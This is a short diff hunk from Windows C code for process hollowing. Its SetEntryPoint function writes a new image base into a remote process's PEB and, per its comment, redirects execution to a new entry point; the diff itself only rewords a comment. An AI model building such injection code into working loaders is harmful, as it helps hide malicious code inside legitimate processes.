@@ -224,7 +224,7 @@ fprintf(stderr, "[-] Alloc failed: %lu\n", GetLastError());
 // patches peb and redirects rcx to the new entry point
 BOOL SetEntryPoint(PROCESS_INFORMATION* pi, DWORD64 pebAddress,
                    DWORD64 remoteBase, DWORD entryPointRVA) {
-    // update imagebaseaddress in peb
+// putting our new base address inside the peb
     SIZE_T bytesWritten = 0;
     if (!WriteProcessMemory(pi->hProcess, (LPVOID)(pebAddress + 0x10),
                             &remoteBase, sizeof(remoteBase), &bytesWritten)) {
